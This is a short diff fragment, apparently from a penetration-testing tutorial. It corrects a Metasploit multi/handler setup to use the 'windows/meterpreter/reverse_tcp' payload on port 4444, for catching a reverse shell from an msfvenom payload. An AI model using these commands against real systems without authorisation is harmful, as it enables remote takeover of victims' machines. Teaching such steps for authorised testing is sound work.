@@ -48,7 +48,7 @@ Most activity involves creating a payload via msfvenom and then establishing a l
 
 `use exploit/multi/handler`
 
-`set PAYLOAD windows/meterpreter_tcp`
+`set PAYLOAD windows/meterpreter/reverse_tcp`
 
 `set LPORT 4444`
 
